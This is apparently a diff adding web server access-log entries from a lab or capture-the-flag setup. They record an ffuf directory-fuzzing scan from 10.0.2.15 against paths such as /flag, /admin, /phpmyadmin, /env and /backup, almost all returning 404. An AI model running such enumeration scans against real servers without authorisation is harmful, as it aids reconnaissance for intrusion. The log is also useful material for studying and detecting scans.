+{"time":"2026-12-09T11:13:54.763Z","source":"10.0.2.15","method":"GET","uri":"/dev","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.763Z","source":"10.0.2.15","method":"GET","uri":"/server-status","protocol":"HTTP/1.1","status":"403","bytes":"476","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.763Z","source":"10.0.2.15","method":"GET","uri":"/monitor","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.764Z","source":"10.0.2.15","method":"GET","uri":"/secret","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.765Z","source":"10.0.2.15","method":"GET","uri":"/phpinfo","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.765Z","source":"10.0.2.15","method":"GET","uri":"/manage","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.765Z","source":"10.0.2.15","method":"GET","uri":"/search","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.766Z","source":"10.0.2.15","method":"GET","uri":"/health","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.766Z","source":"10.0.2.15","method":"GET","uri":"/logs","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.766Z","source":"10.0.2.15","method":"GET","uri":"/robots.txt","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.766Z","source":"10.0.2.15","method":"GET","uri":"/db","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.766Z","source":"10.0.2.15","method":"GET","uri":"/login","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.766Z","source":"10.0.2.15","method":"GET","uri":"/data","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.767Z","source":"10.0.2.15","method":"GET","uri":"/help","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.767Z","source":"10.0.2.15","method":"GET","uri":"/flag.txt","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.767Z","source":"10.0.2.15","method":"GET","uri":"/log","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.767Z","source":"10.0.2.15","method":"GET","uri":"/read","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.767Z","source":"10.0.2.15","method":"GET","uri":"/dashboard","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.768Z","source":"10.0.2.15","method":"GET","uri":"/proxy","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.768Z","source":"10.0.2.15","method":"GET","uri":"/flag","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.768Z","source":"10.0.2.15","method":"GET","uri":"/lib","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.768Z","source":"10.0.2.15","method":"GET","uri":"/error","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.768Z","source":"10.0.2.15","method":"GET","uri":"/kibana","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.768Z","source":"10.0.2.15","method":"GET","uri":"/console","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.769Z","source":"10.0.2.15","method":"GET","uri":"/config","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.769Z","source":"10.0.2.15","method":"GET","uri":"/internal","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.769Z","source":"10.0.2.15","method":"GET","uri":"/cgi-bin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.769Z","source":"10.0.2.15","method":"GET","uri":"/backup","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.769Z","source":"10.0.2.15","method":"GET","uri":"/install","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.770Z","source":"10.0.2.15","method":"GET","uri":"/app","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.770Z","source":"10.0.2.15","method":"GET","uri":"/info.php","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.770Z","source":"10.0.2.15","method":"GET","uri":"/admin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.770Z","source":"10.0.2.15","method":"GET","uri":"/api","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.770Z","source":"10.0.2.15","method":"GET","uri":"/info","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.771Z","source":"10.0.2.15","method":"GET","uri":"/status","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.771Z","source":"10.0.2.15","method":"GET","uri":"/docs","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.754Z","source":"10.0.2.15","method":"GET","uri":"/health","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.754Z","source":"10.0.2.15","method":"GET","uri":"/ping","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.755Z","source":"10.0.2.15","method":"GET","uri":"/debug","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.755Z","source":"10.0.2.15","method":"GET","uri":"/log","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.755Z","source":"10.0.2.15","method":"GET","uri":"/flag","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.755Z","source":"10.0.2.15","method":"GET","uri":"/secret","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.755Z","source":"10.0.2.15","method":"GET","uri":"/kibana","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.756Z","source":"10.0.2.15","method":"GET","uri":"/server-status","protocol":"HTTP/1.1","status":"403","bytes":"476","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.756Z","source":"10.0.2.15","method":"GET","uri":"/install","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.756Z","source":"10.0.2.15","method":"GET","uri":"/search","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.756Z","source":"10.0.2.15","method":"GET","uri":"/dev","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.756Z","source":"10.0.2.15","method":"GET","uri":"/home","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.757Z","source":"10.0.2.15","method":"GET","uri":"/robots.txt","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.757Z","source":"10.0.2.15","method":"GET","uri":"/hidden","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.758Z","source":"10.0.2.15","method":"GET","uri":"/cgi-bin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.758Z","source":"10.0.2.15","method":"GET","uri":"/phpinfo","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.758Z","source":"10.0.2.15","method":"GET","uri":"/help","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.759Z","source":"10.0.2.15","method":"GET","uri":"/info.php","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.759Z","source":"10.0.2.15","method":"GET","uri":"/flag.txt","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.759Z","source":"10.0.2.15","method":"GET","uri":"/read","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.759Z","source":"10.0.2.15","method":"GET","uri":"/server-info","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.759Z","source":"10.0.2.15","method":"GET","uri":"/app","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.759Z","source":"10.0.2.15","method":"GET","uri":"/error","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.760Z","source":"10.0.2.15","method":"GET","uri":"/phpinfo.php","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.760Z","source":"10.0.2.15","method":"GET","uri":"/proxy","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.760Z","source":"10.0.2.15","method":"GET","uri":"/includes","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.760Z","source":"10.0.2.15","method":"GET","uri":"/status","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.760Z","source":"10.0.2.15","method":"GET","uri":"/index","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.761Z","source":"10.0.2.15","method":"GET","uri":"/db","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.762Z","source":"10.0.2.15","method":"GET","uri":"/login","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.762Z","source":"10.0.2.15","method":"GET","uri":"/phpmyadmin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.762Z","source":"10.0.2.15","method":"GET","uri":"/env","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.762Z","source":"10.0.2.15","method":"GET","uri":"/monitor","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.762Z","source":"10.0.2.15","method":"GET","uri":"/dashboard","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.763Z","source":"10.0.2.15","method":"GET","uri":"/portal","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.763Z","source":"10.0.2.15","method":"GET","uri":"/lib","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.763Z","source":"10.0.2.15","method":"GET","uri":"/api","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.763Z","source":"10.0.2.15","method":"GET","uri":"/console","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.763Z","source":"10.0.2.15","method":"GET","uri":"/internal","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.764Z","source":"10.0.2.15","method":"GET","uri":"/backup","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.764Z","source":"10.0.2.15","method":"GET","uri":"/elasticsearch","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.764Z","source":"10.0.2.15","method":"GET","uri":"/config","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.764Z","source":"10.0.2.15","method":"GET","uri":"/logs","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.764Z","source":"10.0.2.15","method":"GET","uri":"/data","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:59.764Z","source":"10.0.2.15","method":"GET","uri":"/manage","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
